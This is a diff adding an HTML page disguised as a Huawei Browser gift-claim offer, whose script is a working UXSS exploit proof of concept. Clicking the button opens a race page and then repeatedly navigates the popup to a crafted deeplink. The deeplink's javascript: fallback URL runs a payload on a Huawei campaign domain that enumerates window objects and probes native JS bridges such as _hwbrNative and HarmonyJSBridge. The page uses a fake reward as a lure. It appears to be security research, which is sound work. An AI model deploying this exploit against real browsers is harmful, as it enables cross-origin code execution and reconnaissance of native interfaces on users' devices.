@@ -1,0 +1,133 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>华为浏览器专属礼遇</title>
+<style>
+body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f5}
+.btn{display:inline-block;padding:14px 40px;background:#c7000b;color:#fff;border-radius:24px;
+     text-decoration:none;font-size:18px;border:none}
+#st{margin-top:24px;color:#888;font-size:12px}
+</style>
+</head>
+<body>
+<h3>华为浏览器专属礼遇已到账</h3>
+<p><button class="btn" id="get">立即领取</button></p>
+<div id="st"></div>
+
+<script>
+'use strict';
+
+/* ================================================================
+ * hub_feeds —— 可重入 + 晚场保险轮询（镜像hub.html v3.1机制）
+ * 目标：feeds-drcn.cloud.huawei.com.cn campaign页 window枚举
+ * ================================================================ */
+
+var RACE_URL = new URL('./race_feeds.html', location.href).href;
+var LATE_ROUNDS = [9000, 12000, 15000, 18000]; /* 晚场保险轮询时刻(ms) */
+
+/* 与race_feeds.html的payload保持一致（改需同步） */
+function WIN_PAYLOAD() {
+  if (window.__ENUM_DONE) { return; }
+  window.__ENUM_DONE = 1;
+  var STD = ["postMessage","blur","focus","close","parent","opener","top","length","frames","closed","location","self","window","document","name","customElements","history","navigation","locationbar","menubar","personalbar","scrollbars","statusbar","toolbar","status","frameElement","navigator","origin","external","screen","innerWidth","innerHeight","scrollX","pageXOffset","scrollY","pageYOffset","visualViewport","screenX","screenY","outerWidth","outerHeight","devicePixelRatio","clientInformation","screenLeft","screenTop","defaultStatus","defaultstatus","styleMedia","trustedTypes","isSecureContext","performance","stop","open","alert","confirm","prompt","print","queueMicrotask","requestAnimationFrame","cancelAnimationFrame","captureEvents","releaseEvents","requestIdleCallback","cancelIdleCallback","getComputedStyle","matchMedia","moveTo","moveBy","resizeTo","resizeBy","scroll","scrollTo","scrollBy","getSelection","find","webkitRequestAnimationFrame","webkitCancelAnimationFrame","fetch","btoa","atob","setTimeout","clearTimeout","setInterval","clearInterval","createImageBitmap","crypto","indexedDB","webkitStorageInfo","sessionStorage","localStorage","scheduler","chrome","caches","cookieStore","launchQueue","sharedStorage","documentPictureInPicture","speechSynthesis","webpackChunk","Turbo","litHtmlVersions","event","crossOriginIsolated","reportError","structuredClone","getScreenDetails","queryLocalFonts","showDirectoryPicker","showOpenFilePicker","showSaveFilePicker","originAgentCluster","credentialless","fence","webkitRequestFileSystem","webkitResolveLocalFileSystemURL","orientation","openDatabase","attr_list","attr","obj","TEMPORARY","PERSISTENT","__ENUM_DONE"];
+  function isOn(k) {
+    return k.length > 2 && k.slice(0, 2) === 'on' && /^[a-z]+$/.test(k.slice(2));
+  }
+  function keep(k) {
+    return STD.indexOf(k) === -1 && !isOn(k);
+  }
+  var found = [];
+  try {
+    for (var k in window) { if (keep(k)) { found.push(k); } }
+  } catch (e) { }
+
+  var out = '<h3>ENUM@' + location.host + ' — ' + found.length +
+    ' js objects (for-in)</h3><pre>' + found.join(', ') + '</pre><hr>';
+  for (var i = 0; i < found.length; i++) {
+    var name = found[i];
+    out += '<b>' + name + '</b>';
+    try {
+      var v = window[name];
+      out += ' (' + typeof v + '):<br>';
+      if (v && (typeof v === 'object' || typeof v === 'function')) {
+        var ms = [];
+        for (var m in v) {
+          try { ms.push('----' + typeof v[m] + ': ' + m); }
+          catch (e2) { ms.push('----ERR: ' + m); }
+        }
+        out += ms.join('<br>') + '<br>';
+      }
+    } catch (e) { out += ' (access error)<br>'; }
+  }
+  out += '<hr><h3>ownProps差集（含不可枚举，for-in会漏）</h3>';
+  var diff = [];
+  try {
+    diff = Object.getOwnPropertyNames(window).filter(function (n) { return keep(n); });
+    out += '<pre>' + diff.join(', ') + '</pre>';
+  } catch (e) { out += '(ERR ' + e + ')'; }
+  out += '<hr><h3>已知桥探测</h3><pre>';
+  var KNOWN = ['_hwbrNative', 'hwbr', 'systemSharingJSInterface', 'jsBridge', 'HarmonyJSBridge'];
+  for (var j = 0; j < KNOWN.length; j++) {
+    try { out += KNOWN[j] + ' => ' + typeof window[KNOWN[j]] + '\n'; }
+    catch (e3) { out += KNOWN[j] + ' => ERR\n'; }
+  }
+  out += '</pre>';
+
+  document.title = 'ENUM-PWNED@' + location.host;
+  try { document.write(out); } catch (e) { }
+  try {
+    alert('[H-016 ENUM] 零click UXSS命中: ' + location.host +
+      '\nfor-in: ' + found.length + ' objects\n' + found.join(', ').substring(0, 600) +
+      '\nownProps差集: ' + diff.length + '\n' + diff.join(', ').substring(0, 400));
+  } catch (e) { }
+}
+
+function RETRY_PAYLOAD() {
+  setTimeout(function () {
+    location.href = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html?sFrom=huaweibrowser&sdkVersion=60109323&app_type=60&viewsId=0&originPageId=173045019541867357';
+  }, 0);
+}
+
+function buildDeeplink() {
+  var js = "javascript:try{if(location.host.indexOf('feeds-drcn.cloud.huawei.com.cn')>-1){(" +
+    WIN_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
+  return 'zzqx9k://gift#want;S.browser_fallback_url=' + encodeURIComponent(js) +
+    ';S.market_referrer=zzqx9k://warm;end';
+}
+
+var DEEPLINK = buildDeeplink();
+var st = document.getElementById('st');
+var w = null;
+var timers = [];
+
+function clearTimers() {
+  timers.forEach(function (t) { clearTimeout(t); });
+  timers = [];
+}
+
+document.getElementById('get').addEventListener('click', function () {
+  clearTimers();
+  /* 可重入：tab关了重开；开着则跨域导航回race_feeds.html（绝对URL） */
+  if (!w || w.closed) {
+    w = window.open(RACE_URL, '_blank');
+  } else {
+    try { w.location = RACE_URL; } catch (e) { w = window.open(RACE_URL, '_blank'); }
+  }
+  if (!w) { st.textContent = 'window.open被拦截，请允许弹窗后重试'; return; }
+  st.textContent = '枚举引擎已武装（race页自主竞速）';
+
+  /* 晚场保险：7s手势门后的轮询（被门拦截=无害；放行=额外窗口） */
+  LATE_ROUNDS.forEach(function (t, i) {
+    timers.push(setTimeout(function () {
+      try {
+        w.location.href = DEEPLINK; /* 跨域location赋值=导航，被onOverrideUrlLoading拦截 */
+        st.textContent = '晚场轮询 ' + (i + 1) + '/' + LATE_ROUNDS.length;
+      } catch (e) { /* tab已关 */ }
+    }, t));
+  });
+});
+</script>
+</body>
+</html>
